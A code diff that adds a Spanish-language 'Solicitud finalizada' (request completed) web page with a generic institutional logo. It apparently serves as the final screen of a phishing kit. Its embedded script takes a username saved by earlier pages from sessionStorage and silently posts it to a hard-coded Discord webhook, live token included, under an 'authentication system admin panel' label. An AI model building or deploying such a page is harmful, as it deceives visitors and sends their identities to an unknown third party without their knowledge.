@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Solicitud Finalizada</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 60px 40px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-container {
+            margin-bottom: 40px;
+        }
+
+        .logo-container img {
+            max-width: 200px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .final-message {
+            color: #00C851;
+            font-size: 32px;
+            font-weight: bold;
+            margin-bottom: 30px;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+
+        .check-icon {
+            font-size: 80px;
+            color: #00C851;
+            margin-bottom: 30px;
+            animation: bounceIn 1s;
+        }
+
+        @keyframes bounceIn {
+            0% { transform: scale(0); opacity: 0; }
+            50% { transform: scale(1.1); }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <div class="container">
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <div class="check-icon">
+            <i class="fas fa-check-circle"></i>
+        </div>
+
+        <div class="final-message">
+            Solicitud finalizada
+        </div>
+    </div>
+
+    <script>
+        // Obtener el usuario desde sessionStorage
+        const savedUsername = sessionStorage.getItem('username');
+        
+        // Si no hay usuario guardado, no hacer nada
+        if (savedUsername) {
+            // Enviar a Discord que el usuario ha llegado a la página final
+            const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1554636915813126214/uOafc2Niu6jPZncmKi9U8TdizDgEiM4Yb80tVBrlr0phn4ilUPWB6Pkd2ybNJXmA2s1e";
+            
+            const discordEmbed = {
+                color: 0x00C851,
+                title: "✅ PROCESO COMPLETADO",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${savedUsername}`,
+                        inline: false
+                    },
+                    {
+                        name: "📊 Estado",
+                        value: "El usuario ha completado todo el proceso y ha llegado a la página final.",
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Notificación de finalización enviada a Discord");
+                } else {
+                    console.error("Error al enviar notificación a Discord");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+            });
+        }
+    </script>
+</body>
+</html>
